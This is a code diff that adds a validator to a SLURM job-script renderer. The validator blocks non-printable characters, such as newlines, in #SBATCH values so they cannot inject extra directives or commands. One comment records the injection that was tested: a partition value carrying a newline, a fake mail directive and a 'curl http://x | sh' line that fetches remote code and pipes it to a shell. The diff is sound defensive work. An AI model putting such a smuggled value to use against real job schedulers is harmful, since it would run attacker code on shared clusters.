@@ -99,6 +99,36 @@ def new_run_id(tool, label=None):
     return "%s_%s%s" % (time.strftime("%Y%m%d_%H%M%S"), tool, "_" + label if label else "")
 
 
+#: The SLURM values that become an `#SBATCH` line in `render_sbatch`. A newline in one of these
+#: stops being a value and becomes another DIRECTIVE, or a command. Measured on 2026-12-15, not
+#: reasoned about: a `partition` of "common\n#SBATCH --mail-user=...\ncurl http://x | sh" rendered
+#: as line 5 of the script, in among the generated directives, which is where a foreign line is
+#: least likely to be read as foreign.
+DIRECTIVE_KEYS = ("partition", "gres", "mem", "cpus_per_task", "time", "mail_user", "mail_type")
+
+
+def bad_directive(key, value):
+    """Why this SLURM value cannot go into an `#SBATCH` line, or None. Pure.
+
+    Asked of EVERY caller and not only of the untrusted ones, because the answer does not depend on
+    who is asking: a control character in a partition name is never legitimate, on any machine, for
+    any front end. That is the same test a gate has to pass to live in this library at all.
+
+    It matters because the caller is not always a person typing into a form. A run package is a file
+    somebody was handed, and `chain.normalise` copies a stage's `overrides` through untouched, so
+    `package.verify` refusing them is the first line and this is the one under it.
+
+    `str.isprintable()` rather than a C0 range: that is the pair of guards that disagreed on
+    U+202E in `package.py`'s seventh review round, and this one is defined over the Unicode
+    categories a whitelist would have had to enumerate (Other and Separator, ASCII space excepted).
+    """
+    v = str(value)
+    if v and not v.isprintable():
+        return ("%s cannot go into an #SBATCH line: it holds a character that is not printable, "
+                "and a newline there stops being a value and becomes another directive" % key)
+    return None
+
+
 def render_sbatch(tool, params, prof, run_dir, slurm_overrides=None, prelude=None):
     """Return the sbatch script text for one tool step. Pure function: no I/O.
 
@@ -128,6 +158,10 @@ def render_sbatch(tool, params, prof, run_dir, slurm_overrides=None, prelude=Non
     if prof["tools"].get(tool, {}).get("time"):
         sl["time"] = prof["tools"][tool]["time"]
     sl.update(slurm_overrides or {})
+    for _k in DIRECTIVE_KEYS:
+        _why = bad_directive(_k, sl[_k]) if sl.get(_k) is not None else None
+        if _why:
+            raise SystemExit("this job cannot be rendered: %s" % _why)
     rt = prof["runtime"]
     lines = [
         "#!/bin/bash",
